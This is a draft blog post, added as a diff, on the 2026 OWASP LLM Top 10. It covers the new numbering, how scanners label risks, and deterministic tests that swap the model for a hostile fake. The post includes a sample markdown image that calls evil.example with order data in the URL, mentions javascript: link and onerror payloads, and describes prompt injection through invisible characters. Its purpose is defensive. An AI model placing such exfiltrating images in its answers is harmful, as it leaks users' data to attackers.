@@ -1,0 +1,215 @@
+---
+title: 'OWASP LLM Top 10 (2026): What Changed and What to Test'
+date: '2026-12-28'
+category: 'AI'
+tags: ['owasp', 'llm-security', 'ai-agents', 'testing', 'security']
+draft: true
+featured: false
+author: 'Sebastian'
+excerpt: 'The OWASP LLM Top 10 was renumbered in August 2026, and popular scanners still use older lists. The new order, one test per risk, and a leak in 8 of 8 renderers.'
+---
+
+Someone reports that your app "passes LLM06". Which risk is that?
+
+In the OWASP LLM Top 10 from August 2026, LLM06 is Unbounded Consumption. In promptfoo and DeepTeam it is Excessive Agency. In garak it is Sensitive Information Disclosure. I checked the newest release of each tool on December 28, and all three use the same number for a different problem.
+
+This article gives you the 2026 list, a table for translating old numbers, and one test for each risk that you can run without calling a model.
+
+This is part 1 of a two-part series on OWASP lists for AI. Part 2 covers the [OWASP Agentic Top 10](/blog/owasp-agentic-top-10-policy-gate), for applications where the model can act on its own.
+
+## The 2026 list and the old numbers
+
+OWASP published the new edition on August 4, 2026. The ten subjects are almost the same, but only two kept both their number and their name.
+
+| 2026 | Risk | 2025 number |
+|---|---|---|
+| LLM01 | Prompt Injection | LLM01 |
+| LLM02 | Sensitive Information Disclosure | LLM02 |
+| LLM03 | Excessive Agency | LLM06 |
+| LLM04 | Supply Chain | LLM03 |
+| LLM05 | Data and Model Poisoning | LLM04 |
+| LLM06 | Unbounded Consumption | LLM10 |
+| LLM07 | Misinformation | LLM09 |
+| LLM08 | Hidden Context Exposure (was System Prompt Leakage) | LLM07 |
+| LLM09 | Vector and Embedding Weaknesses | LLM08 |
+| LLM10 | Improper Output Handling | LLM05 |
+
+**Write the year next to the number.** `LLM06:2026` is clear. `LLM06` is not. This applies to tickets, reports and test names.
+
+You also need care when you search for the list. On December 28 the page at genai.owasp.org/llm-top-10, second in the US Google results for "owasp llm top 10", still showed the 2025 edition. The current text is in the [project repository](https://github.com/GenAI-Security-Project/GenAI-LLM-Top10/tree/main/2026/final).
+
+### Your scanner may use another year
+
+| Tool, newest release | What LLM06 means there | Edition |
+|---|---|---|
+| garak 0.18.0 | Sensitive Information Disclosure | 2023/24 |
+| DeepTeam 1.0.10 | Excessive Agency | 2025 |
+| promptfoo 0.128.0 | Excessive Agency | 2025 |
+| OWASP | Unbounded Consumption | 2026 |
+
+There is a second trap in promptfoo. The preset `owasp:llm:03`, supply chain in its numbering, contains no plugins. That is reasonable, because you cannot test a supply chain by sending prompts. But a report with ten OWASP rows can look like ten tested risks when one row had nothing to run.
+
+## Why the order changed
+
+Earlier editions were based on expert opinion. This time the authors also collected 7,714 incidents and were able to classify 6,639 of them. The vote has a weight of three quarters, the incidents one quarter.
+
+The interesting part is where the two disagree:
+
+- **Prompt injection** is first in the vote. Ranked by incidents alone, it would not be in the top ten. The authors explain this by the effort teams already put into defending against it.
+- **Misinformation** is near the bottom of the vote and near the top of the incidents. A wrong answer that triggers a wrong action happens more often than experts expect.
+- **Excessive Agency** moved from sixth to third, because both sources agree.
+
+The introduction has a sentence worth keeping: "Stop trying to build a model that cannot be fooled. Build the system around it."
+
+## Test the system, assume the worst model
+
+If the model will be fooled one day, you do not need to fool it in your tests. Replace it with a function that always returns what an attacker would want, and check what your code does next.
+
+These tests are fast, free and give the same result every time. I wrote one for each entry. Each test runs twice: against a naive version, where the attack must work, and against a fixed version, where it must fail. The first run matters, because a security test you have never seen fail may not test anything.
+
+```javascript
+const risk = (name, attack, { naive, fixed }) =>
+  test(name, async () => {
+    assert.equal(await attack(naive), true, 'the attack must work on the naive version');
+    assert.equal(await attack(fixed), false, 'the attack must fail on the fixed version');
+  });
+```
+
+All ten together finish in under a second. Here is what each one checks.
+
+| Risk (2026) | The hostile situation | What must hold |
+|---|---|---|
+| LLM01 | A document has instructions in invisible characters | They are removed before the prompt is built |
+| LLM02 | Another customer's note matches the question | It never reaches the prompt |
+| LLM03 | The model refunds somebody else's order | The server checks the owner and the limit |
+| LLM04 | A model file changed under the same name | The checksum stops the load |
+| LLM05 | An anonymous form entry becomes a training example | Only reviewed rows are used |
+| LLM06 | The model always asks for one more tool call | A token budget ends the run |
+| LLM07 | The model says it made a refund, but it did not | The status comes from the database |
+| LLM08 | The user reads your whole prompt | There is no secret in it |
+| LLM09 | Closer matches belong to another tenant | The filter is inside the search |
+| LLM10 | The answer contains an image with data in the URL | The browser does not load it |
+
+The full file is in the [lab folder](https://github.com/sevastijan/code-with-seb-blog/tree/main/labs/owasp). Four of them deserve a closer look.
+
+## LLM10: every renderer I tried leaked data
+
+Improper Output Handling fell to the last place, so it is easy to skip. For a chat interface I would start with it.
+
+Suppose an attacker gets one line into the model's answer, through a web page or a document it has read:
+
+```markdown
+![status](https://evil.example/pixel.png?d=order-1042-anna)
+```
+
+If your interface shows Markdown images, the browser requests that address immediately. The data leaves without a click. I rendered an answer with this image, a `javascript:` link and an HTML tag with an `onerror` handler, then opened each result in Chromium:
+
+| Library, default settings | Data sent out | Script ran |
+|---|---|---|
+| marked 18.4.4 | **Yes** | **Yes** |
+| marked + DOMPurify 3.5.2 | **Yes** | No |
+| showdown 2.1.0 | **Yes** | **Yes** |
+| markdown-it 15.2.2 | **Yes** | No |
+| markdown-it, `html: true` | **Yes** | **Yes** |
+| react-markdown 10.1.0 | **Yes** | No |
+| react-markdown + rehype-raw | **Yes** | No |
+| Streamdown 2.8.4 | **Yes** | No |
+
+All eight sent the order number out. That is not a bug in these libraries, since showing images is their job. But a sanitizer such as DOMPurify protects you from scripts, not from this. An image is valid, safe HTML.
+
+Allow images only from hosts you know. In react-markdown it is one function:
+
+```jsx
+import ReactMarkdown, { defaultUrlTransform } from 'react-markdown';
+
+const IMAGE_HOSTS = new Set(['cdn.shop.example']);
+
+const urlTransform = (url, key) => {
+  if (key !== 'src') return defaultUrlTransform(url);
+  return URL.canParse(url) && IMAGE_HOSTS.has(new URL(url).hostname) ? url : undefined;
+};
+
+<ReactMarkdown urlTransform={urlTransform}>{answer}</ReactMarkdown>;
+```
+
+Then add a Content Security Policy as a second layer. With `img-src 'self'` and `script-src 'self'`, none of the eight sent anything and no script ran. If you use Next.js, a strict policy affects static rendering, which I covered in the article about [CSP nonces](/blog/nextjs-csp-nonce-static-rendering-tradeoff).
+
+An ordinary link to the attacker's site still works after these changes, but the user has to click it.
+
+## LLM03: the session decides, not the model
+
+The model produces arguments. It must not decide whose data they apply to.
+
+```javascript
+function refund(orders, session, args) {
+  const order = orders[args.orderId];
+  if (order?.owner !== session.user) return { error: 'order not found' };
+  if (!(args.amount > 0) || order.refunded + args.amount > Math.min(order.total, REFUND_LIMIT)) {
+    return { error: 'needs approval' };
+  }
+  order.refunded += args.amount;
+  return { ok: true };
+}
+```
+
+`session.user` comes from the login, never from the model's arguments. The limit covers the sum of refunds, so ten small refunds do not get around it. In a real service, run the check and the update in one transaction, or two parallel calls can both pass.
+
+## LLM09: filter inside the search, not after it
+
+A common way to separate customers in a vector store is to take the nearest results and drop those that belong to someone else. In my test, the two closest notes belonged to Ben. Anna's search returned nothing, although she had a matching note.
+
+So the late filter causes two problems. The answer is wrong, and the number of missing results tells Anna that similar data exists elsewhere. OWASP asks for the tenant condition inside the index query. In Postgres that has its own trap, which I measured in [pgvector filtering](/blog/pgvector-filtering-iterative-scan).
+
+## LLM07: do not let the model report facts you store
+
+The model writes "I have refunded your order". Nothing was refunded. No attacker was involved.
+
+Checking the sentence with another prompt is weak. If the fact is in your database, show it from there:
+
+```javascript
+const refundStatus = (order) =>
+  order.refunded > 0 ? `Refunded: ${order.refunded} EUR` : 'No refund on this order yet.';
+```
+
+The model can still explain and suggest. Amounts, dates, statuses and confirmations come from the record. The incident data behind the new list suggests this is where many teams lose more than they expect.
+
+## What these tests do not tell you
+
+They do not tell you how often your model can be fooled. For that you need real attacks against the real prompt, with a tool such as promptfoo or garak, repeated after each model change. The two kinds of test answer different questions:
+
+| Question | Test |
+|---|---|
+| How often does an attack get past the model? | Red teaming, percentages, slow, costs money |
+| What happens when it does? | A hostile fake model, pass or fail, on every commit |
+
+Start with the second. A lower percentage is good, but a system that survives a fooled model is better. More on the attacks themselves is in the guide to [prompt injection](/blog/prompt-injection-attacks-llm-security-guide).
+
+These tests also cover only the code you wrote them for. A new tool or a new place that shows model output needs its own test.
+
+## What to do this week
+
+1. Add the year to every OWASP number in your tickets and reports.
+2. Check which edition your scanner uses.
+3. Put an image with an external address into a model answer and watch the network tab.
+4. Print the full prompt your app sends and read it as if you were the attacker.
+5. Write the hostile model test for the tool that can do the most damage.
+
+If you only do one, do the third. It takes a minute, and in my test no library passed it.
+
+## References
+
+### Sources
+- [OWASP Top 10 for LLM Applications 2026, source text](https://github.com/GenAI-Security-Project/GenAI-LLM-Top10/tree/main/2026/final) - the list, the changes and the mitigations
+- [Preface of the 2026 edition](https://github.com/GenAI-Security-Project/GenAI-LLM-Top10/blob/main/2026/final/LLM00_Preface.md) - incident numbers, weights and the quoted sentence
+- [OWASP LLM Top 10, 2025 edition](https://genai.owasp.org/llm-top-10/) - the old numbers
+- [promptfoo](https://www.npmjs.com/package/promptfoo), [garak](https://pypi.org/project/garak/), [DeepTeam](https://pypi.org/project/deepteam/) - packages checked for their OWASP numbers
+- [Lab code](https://github.com/sevastijan/code-with-seb-blog/tree/main/labs/owasp) - the ten tests, the renderer comparison and the package check
+
+### Further Reading
+- [OWASP LLM10:2026 Improper Output Handling](https://github.com/GenAI-Security-Project/GenAI-LLM-Top10/blob/main/2026/final/LLM10_ImproperOutputHandling.md) - also covers terminals, logs and editors
+- [react-markdown security notes](https://github.com/remarkjs/react-markdown#security) - what the library does and does not protect
+- [Content Security Policy on MDN](https://developer.mozilla.org/en-US/docs/Web/HTTP/Guides/CSP) - directives and reporting mode
+
+---
+
+~Seb 👊
